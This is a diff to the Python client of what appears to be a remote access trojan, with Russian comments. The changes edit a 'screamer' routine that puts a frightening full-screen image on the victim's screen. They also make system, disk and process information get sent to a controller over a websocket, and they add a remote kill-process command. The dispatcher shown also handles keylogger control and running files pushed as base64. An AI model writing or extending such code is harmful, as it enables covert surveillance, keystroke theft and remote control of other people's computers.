@@ -154,17 +154,15 @@ def run_screamer():
         # 1. Звук (резкий крик / писк)
         try:
             if winsound:
-                winsound.Beep(2500, 1000) # Пищим 1 секунду, если нет файла
+                winsound.Beep(2500, 1000) # Пищим 1 секунду
         except: pass
         
         # 2. Картинка
         try:
             if HAVE_PIL:
-                # Отрезаем префикс data:image/jpeg;base64,
                 b64_data = SCREAMER_IMG_B64.split(",")[1]
                 img_data = base64.b64decode(b64_data)
                 img = Image.open(io.BytesIO(img_data))
-                # Растягиваем на весь экран
                 img = img.resize((root.winfo_screenwidth(), root.winfo_screenheight()), Image.Resampling.LANCZOS)
                 photo = ImageTk.PhotoImage(img)
                 lbl = tk.Label(root, image=photo, bg="black")
@@ -175,7 +173,7 @@ def run_screamer():
         except Exception as e:
             tk.Label(root, text="БУ!", fg="white", bg="black", font=("Arial", 200, "bold")).pack(expand=True)
 
-        root.after(3000, root.destroy) # 3 секунды страха
+        root.after(3000, root.destroy)
         root.mainloop()
     threading.Thread(target=_show, daemon=True).start()
 
@@ -472,21 +470,34 @@ def sys_info(cmd):
     try:
         if cmd == "sys_system":
             info = f"OS: {platform.system()} {platform.release()}\nCPU: {platform.processor()}\nRAM: {round(psutil.virtual_memory().total / (1024**3), 2)} GB"
+            send_ws_json({"type": "log", "text": info})
         elif cmd == "sys_cpu":
             info = f"CPU: {psutil.cpu_percent()}%\nRAM: {psutil.virtual_memory().percent}%"
+            send_ws_json({"type": "log", "text": info})
         elif cmd == "sys_disks":
             info = "\n".join([f"{p.device} {p.fstype} {round(p.usage.total / (1024**3), 2)}GB" for p in psutil.disk_partitions()])
-        elif cmd == "sys_net":
-            info = "\n".join([f"{k}: {v}" for k, v in psutil.net_io_counters()._asdict().items()])
+            send_ws_json({"type": "log", "text": info})
         elif cmd == "sys_procs":
-            info = "\n".join([f"{p.info['name']} - {p.info['cpu_percent']}%" for p in psutil.process_iter(['name', 'cpu_percent'])][:10])
+            procs = []
+            for p in psutil.process_iter(['pid', 'name']):
+                try:
+                    procs.append({"pid": p.info['pid'], "name": p.info['name']})
+                except: pass
+            send_ws_json({"type": "proc_list", "client_id": CLIENT_ID, "procs": procs})
         elif cmd == "sys_autorun":
-            info = "Автозапуск: (требуется доп. код)"
-        else:
-            info = "Неизвестная команда"
-        send_ws_json({"type": "log", "text": info})
+            send_ws_json({"type": "log", "text": "Автозапуск: (требуется доп. код)"})
     except Exception as e:
         send_ws_json({"type": "log", "text": f"Ошибка: {e}"})
+
+# ---- УБИЙСТВО ПРОЦЕССОВ ----
+def kill_proc(pid):
+    try:
+        if psutil:
+            p = psutil.Process(int(pid))
+            p.kill()
+            send_ws_json({"type": "log", "text": f"[TASKMGR] Убит процесс: {pid}"})
+    except Exception as e:
+        send_ws_json({"type": "log", "text": f"[TASKMGR] Ошибка: {e}"})
 
 # ---- ЗАПУСК ФАЙЛОВ (ЧЕРЕЗ BASE64) ----
 def run_file_b64(filename, b64data):
@@ -620,6 +631,7 @@ def handle_command(cmd):
     elif name == "kl_stop": stop_keylogger()
     
     elif name.startswith("sys_"): sys_info(name)
+    elif name == "kill_proc": kill_proc(args)
     
     elif name == "run_file_b64":
         if "|||" in args:
